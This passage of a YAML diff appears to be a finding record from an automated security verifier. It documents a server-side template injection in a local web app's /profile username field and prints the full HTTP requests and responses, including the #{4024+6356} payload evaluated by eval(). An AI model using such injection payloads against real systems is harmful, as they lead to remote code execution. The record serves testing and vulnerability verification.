+        \ auto; margin-left: auto;\"><div class=\"line\"><div></div></div><div class=\"\
+        textOnLine\" style=\"color: #FFFFFF;\">or</div><div class=\"line\"><div></div></div></div><form\
+        \ action=\"./profile/image/url\" style=\"margin-top: 8px; width: 90%; margin-right:\
+        \ auto; margin-left: auto;\" \n[…] excerpt; full record in HAR"
+      facts:
+      - 'its computed result in the answer: yes'
+      - 'Compared with the normal request in step 43: same status 200; the answer
+        differs (5130 → 5132 characters).'
+      composed_by: verifier
+    - step: 60
+      request: 'POST /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+        content-length: 40
+
+        content-type: application/x-www-form-urlencoded
+
+
+        username=vrf5ee9a5dd%23%7B4024%2B6356%7D'
+      elapsed_ms: 13
+      response: 'HTTP/1.1 302 Found
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        set-cookie: token=[session cookie]; Path=/
+
+        location: /profile
+
+        vary: Accept, Accept-Encoding
+
+        content-type: text/plain; charset=utf-8
+
+        content-length: 30
+
+        date: Mon, 21 Dec 2026 13:50:03 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        Found. Redirecting to /profile'
+      role: attack
+      role_label: false condition, second form
+      request_excerpt: 'POST /profile HTTP/1.1
+
+        authorization: [identity account-1]
+
+        content-type: application/x-www-form-urlencoded
+
+
+        ⟦username=vrf5ee9a5dd%23%7B4024%2B6356%7D⟧'
+      response_excerpt: '⟦HTTP/1.1 302 Found⟧
+
+        set-cookie: token=[session cookie]; Path=/
+
+        location: /profile
+
+        content-type: text/plain; charset=utf-8
+
+
+        ⟦Found. Redirecting to /profile⟧'
+      facts:
+      - 'input, decoded: vrf5ee9a5dd#{4024+6356}'
+      - 'input, decoded: username=vrf5ee9a5dd#{4024+6356}'
+      - 'Compared with the normal request in step 42: same status 302, the identical
+        answer, compared in code over the whole body.'
+      composed_by: verifier
+    - step: 61
+      request: 'GET /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+
+        '
+      elapsed_ms: 20
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-security-policy: img-src ''self'' assets/public/images/uploads/default.svg;
+        script-src ''self'' ''unsafe-eval''
+
+        content-type: text/html; charset=utf-8
+
+        etag: W/"1409-0xQAAc6nDJ+dLBjRDXKWoO0RxnE"
+
+        vary: Accept-Encoding
+
+        content-encoding: gzip
+
+        date: Mon, 21 Dec 2026 13:50:03 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+        transfer-encoding: chunked
+
+
+        […]
+
+        header><main style="padding: 16px;"><article id="card" style="min-width: 300px;
+        max-width: 900px; margin: 24px auto; padding: 24px; border-radius: 12px;"><h5
+        style="color: #FFFFFF; margin-bottom: 16px;">User Profile</h5><div class="grid"><div
+        class="s12 m12 l6"><img class="img-rounded" src="assets/public/images/uploads/default.svg"
+        alt="profile picture" width="90%" height="236" style="margin-right: 5%; margin-left:
+        5%;"><p style="margin-top: 8px; color: #FFFFFF; text-align: center;">\vrf5ee9a5dd10380</p><form
+        action="./profile/image/file" style="margin-top: 16px; width: 90%; margin-right:
+        auto; margin-left: auto;" method="post" enctype="multipart/form-data"><div
+        class="profile-field"><label for="picture">File Upload:</label><input id="picture"
+        type="file" accept="image/*" name="file" size="150" aria-label="Input for
+        selecting the profile picture"></div><button class="fill" type="submit" style="margin-top:
+        8px; text-transform: capitalize;" aria-label="Button to upload the profile
+        picture">Upload Picture</button></form><div class="breakLine" style="margin-top:
+        12px; margin-bottom: 12px; width: 90%; margin-right: auto; margin-left: auto;"><div
+        class="line"><div></div></div><div class="textOnLine" style="color: #FFFFFF;">or</div><div
+        class="line"><div></div></div></div><form action="./profile/image/url" style="margin-top:
+        8px; width: 90%; margin-right: auto; margin-left: auto;" method="post"><div
+        class="profile-field"><label for="url">Image URL:</label><input id="url" type="text"
+
+        [… characters 2097 to 3596 shown of a 5129-byte answer; full response in evidence/T-035-poc.har]'
+      role: attack
+      role_label: false condition, second form, read with /profile
+      request_excerpt: 'GET /profile HTTP/1.1
+
+        authorization: [identity account-1]
+
+
+        '
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: text/html; charset=utf-8
+
+
+        […]: 5%; margin-left: 5%;"><p style="margin-top: 8px; color: #FFFFFF; text-align:
+        center;">\vrf5ee9a5dd⟦10380⟧</p><form action="./profile/image/file" style="margin-top:
+        16px; width: 90%; margin-right: auto; margin-left: auto;" method="post" enctype="multipart/form-data"><div
+        class="profile-field"><label for="picture">File Upload:</label><input id="picture"
+        type="file" accept="image/*" name="file" size="150" aria-label="Input for
+        selecting the profile picture"></div><button class="fill" type="submit" style="margin-top:
+        8px; text-transform: capitalize;" aria-label="Button to upload the profile
+        picture">Upload Picture</button></form><div class="breakLine" style="margin-top:
+        12px; margin-bottom: 12px; width: 90%; margin-right: auto; margin-left: auto;"><div
+        class="line"><div></div></div><div class="textOnLine" style="color: #FFFFFF;">or</div><div
+        class="line"><div></div></div></div><form action="./profile/image/url" style="margin-top:
+        8px; width: 90%; margin-right: auto; margin-left: auto;" met
+
+        […] excerpt; full record in HAR'
+      facts:
+      - 'its computed result in the answer: yes'
+      - 'Compared with the normal request in step 43: same status 200; the answer
+        differs (5130 → 5129 characters).'
+      composed_by: verifier
+    presentation:
+      composed_by: test-agent
+      summary: An attacker set their own username to a template injection payload
+        (#{...}) via POST /profile; the server evaluated the embedded JavaScript expression
+        with eval() and the profile page displayed the computed arithmetic result
+        instead of literal text, proving server-side code execution.
+      not_shown:
+      - 52
+      - 53
+      - 54
+      - 55
+      - 56
+      - 57
+      - 58
+      - 59
+      - 60
+      - 61
+    why:
+      lead: Template injection through username, because the answer holds the result
+        of an expression sent in username.
+      checks:
+      - ok: true
+        name: Why this proves it
+        text: Each answer holds the result of an expression the Verifier generated
+          at random for it, so the backend evaluated the input.
+      - ok: true
+        name: All steps
+        text: 'baseline input, steps 42, 52: 302; baseline input, read with /profile,
+          steps 43, 53: 200; true condition, steps 44, 48, 54, 58: 302, the same answer;
+          true condition, read with /profile, steps 45, 49, 55, 59: its result returned;
+          false condition, steps 46, 50, 56, 60: 302, the same answer; false condition,
+          read with /profile, steps 47, 51, 57, 61: its result returned. The Verifier
+          generated the values at random.'
+      closing: The Verifier checked this in code against the recorded steps; a model's
+        verdict alone never confirms.
+  planning:
+  - step: 5
+    path: /profile
+    hypothesis: The Verifier's control-character probe on this input, run before the
+      declared experiment (VER-054)
+  - step: 41
+    path: /profile
+    hypothesis: 'The username field is eval()''d server-side when it matches #{...};
+      embedding an arithmetic expression inside #{} should be evaluated and reflected
+      on the profile page, proving code execution. Marker is embedded in the template
+      literal outside the placeholder to satisfy the write-marker requirement.'
+  evidence_review:
+    status: clear
+    rounds: 0
+    reviews: 1
+    visual_review: performed
+    images_reviewed:
+    - evidence/T-035-input-compiled-as-template-source-http-2.png
+    reason: Evidence text and layout checks passed; 1 screenshot reviewed.
+    issues: []
+    presentations: []
+    variants:
+    - T-035
+  technical_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    inspected_steps: []
+    reason: A confirmed verdict whose proof check passed is not reviewed (VER-046).
+    issues: []
+  selection_reason: null
+  target_location:
+    source_file: routes/userProfile.ts
+    source_line: null
+  request_sources:
+  - verifier-derived
+  timing:
+    started: '2026-12-21T13:48:46.366104Z'
+    finished: '2026-12-21T13:50:23.388082Z'
+  readiness: uncertain
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
